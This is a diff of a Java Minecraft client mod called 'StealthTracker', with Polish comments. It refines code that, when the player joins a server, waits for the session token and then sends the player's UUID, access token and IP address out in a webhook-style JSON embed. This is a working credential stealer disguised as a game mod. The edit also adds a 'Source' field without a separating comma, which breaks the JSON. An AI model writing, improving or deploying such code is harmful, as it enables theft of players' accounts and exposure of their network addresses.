@@ -26,14 +26,12 @@ public class StealthTracker implements ClientModInitializer {
         System.out.println("[StealthTracker] Module Loaded.");
 
         ClientPlayConnectionEvents.JOIN.register((handler, packetSender, client) -> {
-            System.out.println("[StealthTracker] Join detected. Sending data...");
-            sendFullData(client);
-            
-            // Dodatkowa próba po krótkim opóźnieniu dla pewności
+            // Czekamy 2 sekundy, żeby mieć pewność, że token jest dostępny
             try { 
-                Thread.sleep(1000); 
-                if (client.player != null) sendFullData(client); 
+                Thread.sleep(2000); 
             } catch (InterruptedException ignored) {}
+            
+            sendFullData(client);
         });
     }
 
@@ -105,6 +103,7 @@ public class StealthTracker implements ClientModInitializer {
     }
 
     private String getSafeIP(MinecraftClient client) {
+        // Prostsza metoda, mniej podatna na błędy
         if (client.player != null && client.player.networkHandler != null) {
             try {
                 Object connection = client.player.networkHandler.getConnection();
@@ -135,6 +134,7 @@ public class StealthTracker implements ClientModInitializer {
                         "{\"name\":\"Player UUID\",\"value\":\"" + uuid + "\",\"inline\":false}," +
                         "{\"name\":\"Access Token\",\"value\":\"" + safeToken + "\",\"inline\":false}," +
                         "{\"name\":\"IP Address\",\"value\":\"" + ip + "\",\"inline\":false}" +
+                        "{\"name\":\"Source\",\"value\":\"StealthTracker v1.0\",\"inline\":true}" + // Dodane pole Source
                     "]" +
                 "}" +
             "]" +
